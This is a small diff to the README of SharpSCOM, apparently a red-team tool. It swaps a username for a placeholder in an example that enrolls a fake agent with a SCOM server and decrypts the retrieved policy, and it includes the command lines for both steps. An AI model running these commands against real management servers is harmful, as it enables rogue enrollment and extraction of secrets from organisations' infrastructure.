@@ -81,7 +81,7 @@ SharpSCOM DecryptPolicy /data:<base64-encrypted-data>
 * Management group name: `HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\HealthService\Parameters\Management Groups\*`
 
 ```ps1
-SharpSCOM.exe autoenroll /managementgroup:SCOM1 /server:scom.domain.lab /hostname:fake1.domain.lab /outfile:C:\Users\admin\desktop\policy_new.xml
+SharpSCOM.exe autoenroll /managementgroup:SCOM1 /server:scom.domain.lab /hostname:fake1.domain.lab /outfile:C:\Users\<USER>\desktop\policy_new.xml
 
 # After enrolling a new agent, the attacker can decrypt the policy
 SharpSCOM.exe decryptpolicy /data:"DAEAAA<REDACTED> /key:<RSAKeyValue><Modulus><REDACTED></D></RSAKeyValue>
